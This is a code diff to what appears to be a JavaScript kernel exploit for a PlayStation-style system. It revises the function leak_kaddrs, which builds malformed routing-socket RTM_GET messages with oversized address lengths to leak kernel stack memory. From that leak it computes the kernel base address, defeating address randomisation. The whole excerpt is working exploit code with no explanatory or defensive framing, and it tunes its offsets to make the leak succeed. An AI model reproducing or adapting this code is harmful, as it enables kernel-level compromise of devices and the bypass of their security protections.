@@ -2,12 +2,10 @@
 const RTM_GET = 4;
 const RTM_VERSION = 5;
 const RTA_DST = 1;
-const RTM_VERSION = 5;
+const RTA_GATEWAY = 2;
 const RTA_AUTHOR = 0x40;
 const STACK_LEN = 0x58;
 const LEAK_LEN = 0xff;
-const DST_LEN = 0x58;
-const AUTHOR_LEN = 0xff;
 
 const NUM_REQS = 3; // 0x80 kmalloc zone since SceKernelAioRWRequest.sizeof * 3 = 0x78
 const NUM_WORKER = 2;
@@ -343,13 +341,17 @@ function leak_kaddrs() {
   msg.rtm.rtm_msglen = rt_msghdr.sizeof;
   msg.rtm.rtm_version = RTM_VERSION;
   msg.rtm.rtm_type = RTM_GET;
-  msg.rtm.rtm_addrs = RTA_DST | RTA_AUTHOR;
+  msg.rtm.rtm_addrs = RTA_DST | RTA_GATEWAY | RTA_AUTHOR;
   msg.rtm.rtm_seq = 0x1234;
 
+  const dst_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
+  dst_addr.sin_len = sockaddr_in.sizeof;
+  dst_addr.sin_family = AF_INET;
+  dst_addr.sin_addr = 0x0100007f; // 127.0.0.1
+	
   const gateway_addr = sockaddr_in.new(msg.addr.add(msg.rtm.rtm_msglen));
   gateway_addr.sin_len = STACK_LEN;
   gateway_addr.sin_family = AF_INET;
-  gateway_addr.sin_addr = 0x0100007f; // 127.0.0.1
 
   msg.rtm.rtm_msglen += STACK_LEN;
 
@@ -358,8 +360,6 @@ function leak_kaddrs() {
   author_addr.sin_family = AF_INET6;
 
   msg.rtm.rtm_msglen += LEAK_LEN;
-
-  const omsglen = msg.rtm.rtm_msglen;
 
   if (fn.write.invoke(leak_fd, msg.addr, msg.rtm.rtm_msglen).eq(-1)) {
     throw new SyscallError(`Unable to write to fd ${leak_fd} !!`);
@@ -373,13 +373,13 @@ function leak_kaddrs() {
     throw new SyscallError(`Unable to close fd ${fd} !!`);
   }
 
-  if (msg.rtm.rtm_msglen === omsglen) {
+  const offset = rt_msghdr.sizeof + sockaddr_in.sizeof + STACK_LEN;
+  const size = msg.rtm.rtm_msglen - offset;
+
+  if (msg.rtm.rtm_msglen < offset) {
     mem.free(msg.addr);
     throw new Error('Unable to leak kernel stack !!');
   }
-
-  const offset = msg.rtm.rtm_msglen - rt_msghdr.sizeof - STACK_LEN;
-  const size = msg.rtm.rtm_msglen - offset;
 
   const stack = new ArrayBuffer(size);
   const view = new DataView(stack);
@@ -389,7 +389,7 @@ function leak_kaddrs() {
 
   logger.info('Leaked kernel stack !!');
 
-  const rtmsg2_ret = view.getBInt(0xa8, true);
+  const rtmsg2_ret = view.getBInt(0x98, true);
   logger.debug(`rtmsg2_ret: ${rtmsg2_ret}`);
 
   kernel_base = rtmsg2_ret.sub(impl.k_route_output_rtmsg2_ret);
